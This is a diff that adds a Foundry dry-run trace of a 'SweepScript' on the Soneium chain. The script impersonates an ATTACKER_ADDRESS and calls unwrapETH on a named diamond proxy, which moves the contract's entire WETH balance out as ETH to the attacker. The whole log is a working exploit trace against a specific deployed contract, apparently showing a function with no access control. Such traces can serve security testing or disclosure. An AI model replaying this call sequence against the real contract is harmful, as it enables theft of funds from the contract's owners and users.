@@ -1,0 +1,42 @@
+PREFLIGHT OK chain=1868 block=32506056 gasPrice=13000000 diamond=0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d codeBytes=935
+DRY-RUN mode (no --broadcast). Simulating on fork; no tx will be sent.
+No files changed, compilation skipped
+Traces:
+  [84190] SweepScript::run()
+    ├─ [0] VM::envOr("DRY_RUN", true) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("ATTACKER_ADDRESS", 0x000000000000000000000000000000000000a11c) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::startPrank(0x000000000000000000000000000000000000a11c)
+    │   └─ ← [Return]
+    ├─ [2555] 0x4200000000000000000000000000000000000006::balanceOf(0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d) [staticcall]
+    │   └─ ← [Return] 3837053739807 [3.837e12]
+    ├─ [0] console::log("Soneium diamond WETH wei", 3837053739807 [3.837e12]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [54377] 0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d::unwrapETH(3837053739807 [3.837e12], 0x000000000000000000000000000000000000a11c, SHA-256: [0x0000000000000000000000000000000000000002])
+    │   ├─ [27771] 0x56598DCF37AC808Cf7d10D8E3BFd4524b6a0F9f4::unwrapETH(3837053739807 [3.837e12], 0x000000000000000000000000000000000000a11c, SHA-256: [0x0000000000000000000000000000000000000002]) [delegatecall]
+    │   │   ├─ [2555] 0x4200000000000000000000000000000000000006::balanceOf(0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d) [staticcall]
+    │   │   │   └─ ← [Return] 3837053739807 [3.837e12]
+    │   │   ├─ [12038] 0x4200000000000000000000000000000000000006::withdraw(3837053739807 [3.837e12])
+    │   │   │   ├─ [79] 0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d::receive{value: 3837053739807}()
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   ├─ emit Withdrawal(param0: 0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d, param1: 3837053739807 [3.837e12])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ [0] 0x000000000000000000000000000000000000a11c::receive{value: 3837053739807}()
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Return] 0x4200000000000000000000000000000000000006, 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE, 3837053739807 [3.837e12]
+    │   └─ ← [Return] 0x4200000000000000000000000000000000000006, 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE, 3837053739807 [3.837e12]
+    ├─ [0] console::log("Soneium unwrap native wei", 3837053739807 [3.837e12]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [2555] 0x4200000000000000000000000000000000000006::balanceOf(0x7E36665858D17FD1CbFd4Fd464d2a3Da49aa3B9d) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+
+Script ran successfully.
+
+== Logs ==
+  Soneium diamond WETH wei 3837053739807
+  Soneium unwrap native wei 3837053739807
